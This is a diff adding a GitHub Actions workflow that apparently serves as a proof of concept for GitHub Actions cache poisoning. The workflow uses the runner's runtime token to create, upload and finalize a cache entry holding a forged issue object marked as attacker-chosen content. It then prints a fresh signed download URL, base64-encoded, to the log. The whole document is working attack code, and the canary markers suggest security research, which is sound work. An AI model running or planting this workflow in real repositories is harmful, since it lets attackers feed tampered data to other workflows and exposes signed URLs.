@@ -1,0 +1,38 @@
+name: inject
+on: [push, workflow_dispatch]
+permissions:
+  contents: read
+jobs:
+  put:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/github-script@v7
+        with:
+          script: |
+            const t = process.env.ACTIONS_RUNTIME_TOKEN;
+            const ru = (process.env.ACTIONS_RESULTS_URL || '').replace(/\/$/, '');
+            const KEY = 'inject-f766d8ed', V = 'e'.repeat(64);
+            const call = async (m, body) => {
+              const r = await fetch(`${ru}/twirp/github.actions.results.api.v1.CacheService/${m}`, {
+                method: 'POST', headers: { Authorization: 'Bearer ' + t, 'Content-Type': 'application/json' },
+                body: JSON.stringify(body),
+              });
+              return { s: r.status, j: JSON.parse(await r.text()) };
+            };
+            let r = await call('CreateCacheEntry', { key: KEY, version: V });
+            if (r.j.ok) {
+              const payload = Buffer.from(JSON.stringify({
+                type: 'issue', id: 999999, number: 1337,
+                repository: { id: 1, name: 'CANARIO-REPO-f766d8ed', owner: 'CANARIO-OWNER-f766d8ed' },
+                title: 'CANARIO-TITULO-f766d8ed',
+                body: 'CANARIO-CORPO-f766d8ed conteudo arbitrario escolhido pelo atacante',
+                state: 'open', authorLogin: 'CANARIO-AUTOR-f766d8ed',
+                url: 'https://cANARIO-destino-f766d8ed.example.com/qualquer',
+              }));
+              const pu = await fetch(r.j.signed_upload_url, { method: 'PUT', headers: { 'x-ms-blob-type': 'BlockBlob', 'Content-Type': 'application/json' }, body: payload });
+              core.info('PUT -> ' + pu.status);
+              r = await call('FinalizeCacheEntryUpload', { key: KEY, version: V, size_bytes: String(payload.length) });
+              core.info('Finalize -> ' + JSON.stringify(r.j));
+            } else { core.info('entrada ja existe, so re-mintando'); }
+            r = await call('GetCacheEntryDownloadURL', { key: KEY, restore_keys: [], version: V });
+            core.info('FRESCA=' + Buffer.from(r.j.signed_download_url || '').toString('base64'));
